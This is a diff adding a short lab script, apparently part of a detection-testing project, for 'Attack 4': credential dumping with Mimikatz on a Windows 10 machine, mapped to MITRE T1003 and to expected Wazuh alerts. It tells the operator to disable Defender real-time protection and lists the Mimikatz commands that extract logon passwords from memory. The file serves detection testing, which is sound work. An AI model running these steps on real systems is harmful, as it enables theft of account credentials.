@@ -1,0 +1,14 @@
+# ============================================================
+# Attack 4 — Credential Dumping with Mimikatz
+# MITRE ATT&CK: T1003 (OS Credential Dumping)
+# Target: Windows 10 victim (run locally as Administrator)
+# Expected Wazuh alerts: Process creation via Event 4688
+#                        (rule 67027) — PARTIAL detection
+# ============================================================
+# WARNING: Run ONLY in an isolated lab environment you own.
+# Prerequisite: Disable Defender real-time protection.
+# Prerequisite: Download mimikatz and run from its directory.
+# ============================================================
+
+mimikatz # privilege::debug
+mimikatz # sekurlsa::logonpasswords
